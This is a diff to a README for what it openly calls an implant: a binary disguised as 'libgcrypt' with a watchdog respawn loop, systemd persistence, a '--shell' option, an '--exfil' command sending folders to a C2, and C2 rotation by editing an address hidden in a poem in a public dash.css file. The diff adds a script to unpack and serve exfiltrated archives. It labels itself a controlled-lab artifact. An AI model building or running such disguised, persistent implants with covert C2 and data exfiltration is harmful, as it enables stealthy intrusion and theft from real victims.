@@ -20,6 +20,7 @@ poem).
 | `run-in-kali.sh` | runner (subcommands): `fg` default, `bg`, `supervise`, `stop`, `status`, `resolve`, `rotate`. |
 | `watchdog.sh` | respawn loop used by `bg`: relaunches the implant 2 s after it exits or is killed. |
 | `persist.sh` | install/uninstall a systemd unit (`Restart=always`) so it also survives reboot. |
+| `pull-exfil.sh` | pull what the C2 exfiltrated out of Kali: unpack the newest `exfil-*.tgz` into `received/`, or `serve` it over HTTP to download from the host. |
 | `build-libgcrypt.sh` | rebuild `libgcrypt` natively inside Kali (guarantees a perfect glibc match). |
 
 The ELF is a 64-bit little-endian binary, verified running on Debian/Ubuntu
@@ -29,7 +30,7 @@ works. If in doubt, run `./build-libgcrypt.sh`.
 ## Quick test (offline, self-contained)
 
 ```bash
-chmod +x libgcrypt run-in-kali.sh build-libgcrypt.sh
+chmod +x libgcrypt run-in-kali.sh watchdog.sh persist.sh pull-exfil.sh build-libgcrypt.sh
 ./run-in-kali.sh resolve     # -> prints  92.119.165.74 fresh
 ```
 
@@ -98,6 +99,27 @@ SUPPORT_URL=… ./libgcrypt --shell
 ./libgcrypt --exfil /root/some/dir
 ```
 
+## Get the exfiltrated files out of Kali
+
+The C2 writes every exfil to `exfil-<ts>.tgz` **in this folder**, so whatever you
+pull stays on the Kali box until you move it:
+
+```bash
+# exfil a folder (SUPPORT_URL so the C2 is resolved offline)
+SUPPORT_URL=http://127.0.0.1:8081/ejejejdfbbebe/nodejs.org/refs/heads/main/static/dash.css \
+  ./libgcrypt --exfil /root/shots
+
+./pull-exfil.sh          # unpack the newest exfil-*.tgz -> ./received/
+./pull-exfil.sh list     # list the archives (no unpack)
+./pull-exfil.sh all      # unpack every archive
+./pull-exfil.sh serve    # serve ./received/ over HTTP (default :8000)
+```
+
+`serve` prints a URL like `http://192.168.x.x:8000/`; open it from your host
+browser and download the file (the VM must be reachable — bridged, or a NAT
+port-forward). Or just copy `exfil-*.tgz` out via a shared folder or
+drag-and-drop.
+
 ## Rotating the C2 (the whole point)
 
 Rotation is a **one-word edit in a public file**, never a new binary:
@@ -123,7 +145,7 @@ You can also edit `dash.css` by hand and re-run `resolve`, or point
   skip it and edit the poem to a different address instead).
 * No external network calls — only to the address resolved from `dash.css`.
 * Everything writes under `$HOME`; exfil files land in this folder as
-  `exfil-<ts>.tgz`.
+  `exfil-<ts>.tgz` (use `./pull-exfil.sh` to unpack or serve them).
 * `persist.sh` needs root (it writes a systemd unit); `bg` needs the one `ip
   addr add` line only.
 * This is a controlled-lab artifact. Keep it inside the VM.
